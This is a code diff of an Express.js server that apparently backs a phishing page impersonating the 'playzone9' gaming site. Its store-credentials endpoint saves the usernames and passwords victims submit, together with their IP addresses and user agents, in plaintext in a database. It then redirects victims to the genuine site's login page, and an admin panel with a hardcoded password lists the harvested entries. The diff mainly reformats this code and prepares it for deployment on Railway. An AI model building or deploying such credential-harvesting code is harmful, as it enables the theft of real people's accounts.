@@ -7,127 +7,178 @@ const session = require("express-session");
 
 const app = express();
 const PORT = process.env.PORT || 3001;
-const DB_FILE = "credentials.db";
+const DB_FILE = path.join(__dirname, "credentials.db");
 
-// Suppress the MemoryStore warning for cleaner production logs
-process.env.NODE_ENV = 'production';
+// Production flags for Railway
+app.set("trust proxy", 1);
+app.disable("x-powered-by");
+
+app.use(express.json());
 
 /* ===========================
-   1. DEBUG LOGGER
+   LOGGER
 =========================== */
 app.use((req, res, next) => {
   const start = Date.now();
-  res.on('finish', () => {
-    console.log(`[${new Date().toISOString()}] ${req.method} ${req.path} ${res.statusCode} - ${Date.now() - start}ms`);
+  res.on("finish", () => {
+    console.log(
+      `${new Date().toISOString()} | ${req.method} ${req.url} | ${
+        res.statusCode
+      } | ${Date.now() - start}ms`
+    );
   });
   next();
 });
 
 /* ===========================
-   2. SESSION CONFIG
+   SESSION
 =========================== */
-app.use(session({
-  secret: "playzone9-admin-secret-key-2026",
-  resave: false,
-  saveUninitialized: false,
-  cookie: { secure: false, maxAge: 24 * 60 * 60 * 1000 }
-}));
+app.use(
+  session({
+    secret: "playzone9-super-secret-key-2026",
+    resave: false,
+    saveUninitialized: false,
+    cookie: {
+      secure: false, // Railway handles SSL
+      maxAge: 86400000
+    }
+  })
+);
 
 /* ===========================
-   3. DATABASE
+   DATABASE
 =========================== */
 let db = null;
-
-async function initDatabase() {
+async function init() {
   try {
     const SQL = await initSqlJs();
-    if (fs.existsSync(DB_FILE)) {
-      db = new SQL.Database(fs.readFileSync(DB_FILE));
-    } else {
-      db = new SQL.Database();
-    }
-    db.run(`CREATE TABLE IF NOT EXISTS credentials (id INTEGER PRIMARY KEY AUTOINCREMENT, username TEXT, password TEXT, ip_address TEXT, user_agent TEXT, created_at TEXT)`);
-    console.log("✅ Database Ready");
+    db = fs.existsSync(DB_FILE)
+      ? new SQL.Database(fs.readFileSync(DB_FILE))
+      : new SQL.Database();
+    db.run(
+      "CREATE TABLE IF NOT EXISTS credentials (id INTEGER PRIMARY KEY AUTOINCREMENT, username TEXT, password TEXT, ip_address TEXT, user_agent TEXT, created_at TEXT)"
+    );
+    console.log("✅ Database Initialized");
   } catch (err) {
-    console.error("❌ Database Error:", err);
+    console.error("❌ Database Init Error:", err);
   }
 }
 
-function saveDatabase() {
+function save() {
   if (!db) return;
-  fs.writeFileSync(DB_FILE, Buffer.from(db.export()));
+  try {
+    const data = db.export();
+    fs.writeFileSync(DB_FILE, Buffer.from(data));
+  } catch (err) {
+    console.error("❌ Database Save Error:", err);
+  }
 }
 
 /* ===========================
-   4. CORE ROUTES
+   ROUTES
 =========================== */
-app.use(express.json());
 
-// Health Check (Top Priority)
+// 1. Health Check (VITAL FOR RAILWAY)
 app.get("/health", (req, res) => res.status(200).send("OK"));
 
-// Home Route
+// 2. Homepage (Explicit)
 app.get("/", (req, res) => res.sendFile(path.join(__dirname, "index.html")));
 
-// Protect admin.html
+// 3. Admin Protection
 app.use((req, res, next) => {
-  if (req.path === "/admin.html" && (!req.session || !req.session.isAdmin)) return res.redirect("/");
+  if (req.path === "/admin.html") {
+    if (!req.session || !req.session.isAdmin) return res.redirect("/");
+  }
   next();
 });
 
+// 4. Static Files
 app.use(express.static(__dirname));
 
 /* ===========================
-   5. API & AUTH
+   APIS
 =========================== */
-const ADMIN_USERNAME = "ArpitY181104";
-const ADMIN_PASSWORD = "ChalLawdeNikal@123443";
+const ADMIN_U = "ArpitY181104";
+const ADMIN_P = "ChalLawdeNikal@123443";
 
 app.post("/api/store-credentials", (req, res) => {
   const { username, password } = req.body || {};
   const u = (username || "").trim();
   const p = (password || "").trim();
 
-  if (u === ADMIN_USERNAME && p === ADMIN_PASSWORD) {
+  if (u === ADMIN_U && p === ADMIN_P) {
     req.session.isAdmin = true;
     req.session.adminUsername = u;
     return res.json({ ok: true, isAdmin: true, redirectUrl: "/admin.html" });
   }
 
   if (db) {
-    db.run(`INSERT INTO credentials VALUES (NULL, ?, ?, ?, ?, ?)`, 
-      [u, p, req.headers["x-forwarded-for"] || req.ip, req.headers["user-agent"], new Date().toISOString()]);
-    saveDatabase();
+    const ip = req.headers["x-forwarded-for"] || req.socket.remoteAddress;
+    const ua = req.headers["user-agent"];
+    db.run("INSERT INTO credentials VALUES (NULL, ?, ?, ?, ?, ?)", [
+      u,
+      p,
+      ip,
+      ua,
+      new Date().toISOString()
+    ]);
+    save();
   }
-  res.json({ ok: false, redirectUrl: "https://www.playzone9.games/" });
+  res.json({ ok: false, redirectUrl: "https://www.playzone9.games/login" });
 });
 
-// Admin API
-const requireAdmin = (req, res, next) => (req.session && req.session.isAdmin) ? next() : res.status(401).end();
+app.get("/api/admin/check-session", (req, res) => {
+  res.json({
+    ok: true,
+    isAdmin: !!(req.session && req.session.isAdmin),
+    username: req.session ? req.session.adminUsername : null
+  });
+});
 
-app.get("/api/admin/check-session", (req, res) => res.json({ ok: true, isAdmin: !!(req.session && req.session.isAdmin), username: req.session?.adminUsername }));
-app.post("/api/admin/logout", (req, res) => req.session ? req.session.destroy(() => res.json({ ok: true })) : res.json({ ok: true }));
+app.post("/api/admin/logout", (req, res) => {
+  if (req.session) req.session.destroy(() => res.json({ ok: true }));
+  else res.json({ ok: true });
+});
 
-app.get("/api/admin/credentials", requireAdmin, (req, res) => {
+app.get("/api/admin/credentials", (req, res) => {
+  if (!req.session || !req.session.isAdmin) return res.status(401).end();
   try {
-    const resArr = db.exec(`SELECT * FROM credentials ORDER BY id DESC`);
-    const data = resArr.length ? resArr[0].values.map(r => ({ id: r[0], username: r[1], password: r[2], ip_address: r[3], user_agent: r[4], created_at: r[5] })) : [];
+    const result = db.exec("SELECT * FROM credentials ORDER BY id DESC");
+    const data = result.length
+      ? result[0].values.map(r => ({
+          id: r[0],
+          username: r[1],
+          password: r[2],
+          ip_address: r[3],
+          user_agent: r[4],
+          created_at: r[5]
+        }))
+      : [];
     res.json({ ok: true, data });
-  } catch (e) { res.status(500).end(); }
+  } catch (err) {
+    res.status(500).end();
+  }
 });
 
-app.delete("/api/admin/credentials/:id", requireAdmin, (req, res) => {
+app.delete("/api/admin/credentials/:id", (req, res) => {
+  if (!req.session || !req.session.isAdmin) return res.status(401).end();
   db.run("DELETE FROM credentials WHERE id = ?", [req.params.id]);
-  saveDatabase();
+  save();
   res.json({ ok: true });
 });
 
 /* ===========================
-   6. START SERVER (INSTANT)
+   START
 =========================== */
-// We listen IMMEDIATELY so Railway Proxy finds the app right away
 app.listen(PORT, "0.0.0.0", () => {
-  console.log(`✅ Server live on port ${PORT}`);
-  // Database initializes in the background
-  initDatabase();
+  console.log(`✅ Server listening on port ${PORT}`);
+  init();
 });
+
+// Error handling to prevent crash
+process.on("uncaughtException", err =>
+  console.error("Uncaught Exception:", err)
+);
+process.on("unhandledRejection", err =>
+  console.error("Unhandled Rejection:", err)
+);
